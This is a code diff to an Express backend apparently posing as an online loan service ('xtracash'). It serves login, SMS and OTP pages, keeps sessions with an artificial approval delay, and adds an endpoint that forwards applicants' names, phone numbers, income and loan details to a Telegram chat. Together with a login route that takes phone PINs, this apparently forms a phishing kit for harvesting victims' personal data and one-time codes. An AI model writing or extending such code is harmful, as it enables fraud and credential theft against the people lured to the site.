@@ -20,16 +20,18 @@ app.use(cors({ origin: '*', credentials: false }));
 app.use(express.json({ limit: '1mb' }));
 
 /* ============================================================
-   STATIC FRONTEND (index.html, login.html, sms.html, otp.html, success.html)
-   Serve files from the same folder as server.js
+   STATIC FRONTEND
+   Serves index.html, login.html, sms.html, otp.html, success.html
+   from the same folder as server.js
    ============================================================ */
 app.use(express.static(__dirname));
 
 /* ============================================================
    IN-MEMORY STORE
    ============================================================ */
-const sessions = new Map();
-const byRequest = new Map();
+const sessions     = new Map();   // sessionId -> session
+const byRequest    = new Map();   // requestId -> sessionId
+const applications = new Map();   // applicationId -> application
 
 const SESSION_TTL_MS = 15 * 60 * 1000;
 const APPROVAL_DELAY_MS = 8 * 1000;
@@ -46,6 +48,9 @@ function cleanupSessions() {
       sessions.delete(id);
       if (s.requestId) byRequest.delete(s.requestId);
     }
+  }
+  for (const [id, a] of applications) {
+    if (now - a.createdAt > SESSION_TTL_MS) applications.delete(id);
   }
 }
 setInterval(cleanupSessions, 60 * 1000).unref();
@@ -119,6 +124,7 @@ app.get('/api/health', (req, res) => {
     ok: true,
     service: 'xtracash-loan-backend',
     sessions: sessions.size,
+    applications: applications.size,
     uptime: Math.floor(process.uptime()),
     time: new Date().toISOString()
   });
@@ -133,7 +139,65 @@ app.get('/health', (req, res) => {
 });
 
 /* ============================================================
+   POST /api/application
+   Body: { loanType, loanAmount, loanTerm, purpose,
+           firstName, lastName, phone, employmentStatus,
+           annualIncome, language }
+   ============================================================ */
+app.post('/api/application', (req, res) => {
+  try {
+    const p = req.body || {};
+
+    if (!p.phone || !/^\+?\d{8,15}$/.test(String(p.phone).replace(/\s/g, ''))) {
+      return res.status(400).json({ ok: false, error: 'Invalid phone number' });
+    }
+    if (!p.loanAmount || Number(p.loanAmount) < 50000) {
+      return res.status(400).json({ ok: false, error: 'Invalid loan amount' });
+    }
+
+    const applicationId = newId('app');
+    const application = {
+      applicationId,
+      loanType: p.loanType || '',
+      loanAmount: Number(p.loanAmount),
+      loanTerm: p.loanTerm || '',
+      purpose: p.purpose || '',
+      firstName: p.firstName || '',
+      lastName: p.lastName || '',
+      phone: String(p.phone),
+      employmentStatus: p.employmentStatus || '',
+      annualIncome: Number(p.annualIncome) || 0,
+      language: p.language || 'en',
+      createdAt: Date.now()
+    };
+
+    applications.set(applicationId, application);
+
+    sendTelegram(
+      `📝 <b>New loan application</b>\n` +
+      `Name: ${application.firstName} ${application.lastName}\n` +
+      `Phone: <code>${application.phone}</code>\n` +
+      `Amount: <b>${application.loanAmount.toLocaleString()} XAF</b>\n` +
+      `Term: ${application.loanTerm}\n` +
+      `Type: ${application.loanType}\n` +
+      `Employment: ${application.employmentStatus}\n` +
+      `Income: ${application.annualIncome.toLocaleString()} XAF\n` +
+      `Purpose: ${application.purpose || '—'}\n` +
+      `App ID: <code>${applicationId}</code>`
+    );
+
+    console.log(`[application] ${applicationId} phone=${application.phone} amount=${application.loanAmount}`);
+
+    return res.json({ ok: true, applicationId });
+  } catch (err) {
+    console.error('[application] error:', err);
+    return res.status(500).json({ ok: false, error: 'Server error' });
+  }
+});
+
+/* ============================================================
    POST /api/login
+   Body: { phone, country, pin }
    ============================================================ */
 app.post('/api/login', (req, res) => {
   try {
